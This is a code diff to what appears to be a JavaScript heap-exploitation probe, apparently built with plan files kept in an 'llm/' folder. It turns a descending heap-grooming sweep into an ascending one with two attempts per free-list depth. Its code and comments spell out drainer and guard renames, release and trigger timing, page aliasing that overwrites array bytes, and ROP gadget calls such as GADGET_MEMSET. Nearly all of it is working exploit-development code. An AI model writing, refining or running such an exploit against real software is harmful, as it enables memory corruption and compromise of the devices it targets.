@@ -3,10 +3,10 @@
  * floor aim.
  *
  * Phase 1 of llm/HEAP-SOLVER-PLAN.md. It runs the whole construction from
- * llm/HANDOFF-PLACEMENT.md, then the solver wave: release, commit, a descending sweep of
+ * llm/HANDOFF-PLACEMENT.md, then the solver wave: release, commit, an ascending sweep of
  * drainer renames, two guard renames and the trigger, with the aim fixed at 0x340. The sweep
- * exists because the class-42 free list's f cannot be read over IPC: the wave drains it with
- * the largest mix it may need, then steps f down to zero, and the readback is the verdict.
+ * exists because the class-42 free list's f cannot be read over IPC: the wave absorbs it one
+ * chunk at a time, from f = 0 up, and the readback is the verdict.
  * Every attempt uses the only aim that cannot cross the array for any run size.
  *
  * Every step log names its action, so a run's order reads straight off the log. Two readings
@@ -581,7 +581,7 @@ export async function run() {
     await log("==============================");
     await log("Solver probe: construction and one shot at the floor aim");
     await log("==============================");
-    await log("Scope: one descending sweep per boot; the copy writes 0x13 bytes into the array on a hit.");
+    await log("Scope: one ascending sweep per boot; the copy writes 0x13 bytes into the array on a hit.");
 
     const tracker = beginAllocationTracking();
 
@@ -2440,13 +2440,22 @@ const DRAINER_PATH_BYTES = 0x301;
 const DRAINER_SHORT_DEST_BYTES = 0x40;
 const DRAIN_STEP_NS = 50000n;
 /*
- * One parking retry per sweep. A miss whose handlers never parked says nothing about f: the
- * copies went into freshly freed chunks and the header landed somewhere the aim never
- * assumed, so the same f gets a fresh attempt before the sweep descends. The fork gates its
- * copy on the dose read; a linear ROP frame cannot branch on the counter reply, so the
- * post-attempt parked verdict plays the gate.
+ * The parking retry is off: SWEEP_ATTEMPTS_PER_F already re-measures the same f, and the
+ * repeat is the more honest instrument because it reports the heap level it found. The
+ * mechanism stays coded for the composition probes that read a single attempt's parking.
+ * The fork gates its copy on the dose read; a linear ROP frame cannot branch on the counter
+ * reply, so the post-attempt parked verdict plays the gate.
  */
-const SWEEP_PARKING_RETRIES = 1;
+const SWEEP_PARKING_RETRIES = 0;
+/*
+ * Attempts per f. The repeat is the differential that says whether an attempt leaves the heap
+ * where it found it, not a second chance: the release hands page P to the first carve after it,
+ * so a repeat at the same f measures the landscape the previous attempt left. Two repeats with
+ * the same free level and the same dose say the state came back; a drift says every later f is
+ * measured somewhere else, which is the measurement the campaign needs before it can trust a
+ * multi-f sweep at all.
+ */
+const SWEEP_ATTEMPTS_PER_F = 2;
 /* Snapshots of the two completion bytes while the handlers come in. */
 /*
  * The trigger fires 200 us after the guard gate, on the worker's own sleep, so its request
@@ -2502,9 +2511,8 @@ const DONE_COMMIT = 0x538;
  * parking lived or died with microsecond drift (alive 2026-12-08 12:40 and 14:20, dead on all
  * seven attempts at 14:46: the handlers served through, the trigger's copies took the guards'
  * freshly freed chunks by LIFO, and the header wrote 0x330 early, inside P). The earlier 2 ms
- * reading of 2026-12-07 predates the descending sweep's drainer stage, which now spaces the
- * renames behind the lead; a deep-stream arrival is the fork's measured law, not that
- * four-guard form's.
+ * reading of 2026-12-07 predates the sweep's drainer stage, which now spaces the renames behind
+ * the lead; a deep-stream arrival is the fork's measured law, not that four-guard form's.
  */
 const RELEASE_LEAD_NS = 2000000n;
 /*
@@ -3784,16 +3792,24 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         " kick=" + signedHex(kickBytes) + " clones=" + signedHex(cloneCost));
 
     /*
-     * The descending sweep: the free list cannot be read over IPC, so the wave drains it with
-     * the largest mix it may need and steps down until the readback aliases. One attempt per
-     * f, no re-arm of P: a miss is a short write by construction, and the next composition is
-     * measured on the heap the previous one left. The retry at a given f is a whole boot.
+     * The ascending sweep: the free list cannot be read over IPC, so the wave absorbs it one
+     * chunk at a time, starting at f = 0. The order carries more weight than the range. The release
+     * returns page P to the buddy's one-page list, and the first attempt's guards are the ones
+     * that carve it: every later attempt carves whatever its predecessor freed, so only the
+     * first attempt owns the geometry the aim assumes. Starting at 0 gives that attempt to the
+     * f the fork's own shape requires (WAVE-23), and a miss there means the free list outlasted
+     * the drainers, which is the direction the walk moves. Each f gets two attempts: the second
+     * is the differential, not a second chance, and it says whether the first gave the heap
+     * back. No re-arm of P between them, so the next composition is measured on the heap the
+     * previous one left, and a retry at a given f is a whole boot.
      */
     let lastAttempt = null;
 
     let retriesLeft = SWEEP_PARKING_RETRIES;
 
-    for (let fTry = DRAIN_MAX_F; fTry >= 0; fTry--) {
+    for (let step = 0; step < (DRAIN_MAX_F + 1) * SWEEP_ATTEMPTS_PER_F; step++) {
+        const fTry = Math.floor(step / SWEEP_ATTEMPTS_PER_F);
+        const repeat = step % SWEEP_ATTEMPTS_PER_F;
         const plan = planDrainComposition(fTry);
 
         if (!plan.ok) {
@@ -3855,6 +3871,10 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
          * zero means the snapshot never ran, so a byte not parked is distinct from no byte.
          */
         call_rop(GADGET_MEMSET, prepared.parkedBuf, 0xffn, 8n);
+
+        /* The attempt's own heap level, before its frame and again after it joins: the pair is
+         * the per-attempt differential the repeat compares. */
+        const attemptStart = sampleFree(readerSession, packet);
 
         const launched = [
             prepared.commit
@@ -4049,6 +4069,11 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
             ? prepared.accounting.map(buffer => parseCounterReply(buffer))
             : prepared.accounting.map(() => failure("trigger", "no accounting reply"));
         const reported = accounting.map(reply => reply.ok ? base.free - reply.free : null);
+        /* Whether the attempt charged a page is the one per-attempt read the counter can give:
+         * a page in band means the guards or the drainers carved, a low charge means they were
+         * served from the free list and nothing new was carved. */
+        const attemptDose = reported.some(charge => charge !== null &&
+            GATE_BANDS.some(band => charge >= band[0] && charge <= band[1]));
         const readbackAfter = readbackBefore
             ? readbackEntries.map(entry => measureStorageReadback(entry, prepared.readbackBufs))
             : null;
@@ -4094,11 +4119,13 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
 
         const sweepText = [
             "Sweeping f=" + fTry,
-            "attempt=0",
+            "repeat=" + repeat + "/" + SWEEP_ATTEMPTS_PER_F,
             "drainers=" + attemptDrainers.length + "/" + parkedDrainers,
             "guards=" + waveGuards.length + "/" + parkedGuards,
             "parked=" + parked + "/" + plan.totalWorkers,
             "readback=" + verdict,
+            "free=" + (after.ok && attemptStart.ok ? signedHex(after.free - attemptStart.free) : "?"),
+            "dose=" + (attemptDose ? "page" : "chunks"),
             "action=" + decision.action,
             "charges=" + reported.map(charge =>
                 charge === null ? "?" : signedHex(charge)).join(","),
@@ -4120,15 +4147,23 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
 
         note(sweepText);
 
-        lastAttempt = {fTry, plan, verdict, hit, reported, waited, hold, commitLaunched,
+        lastAttempt = {fTry, repeat, plan, verdict, hit, reported, waited, hold, commitLaunched,
             after, readbackAfter, verdicts, fireLaunched, fireAttempts, drainersLaunched,
             drainAttempts, joined, joinedAll, parked, parkedGuards, parkedDrainers,
             decision, attemptDrainers, attemptCommit, attemptTrigger};
 
+        /* The terminal case: the walk reached the largest composition it can build and the
+         * readback still reads original. That is not "f is too high" any more, it is the
+         * range's end, and the free list is longer than the drainers can absorb. */
+        if (decision.action === "advance" && step >= (DRAIN_MAX_F + 1) * SWEEP_ATTEMPTS_PER_F - 1) {
+            decision.reason = "the range is exhausted at f=" + DRAIN_MAX_F +
+                ": the free list is longer than the drainers can absorb";
+        }
+
         if (decision.action === "retry") {
             retriesLeft--;
-            fTry++;
-        } else if (decision.action !== "descend") {
+            step--;
+        } else if (decision.action !== "advance") {
             break;
         }
     }
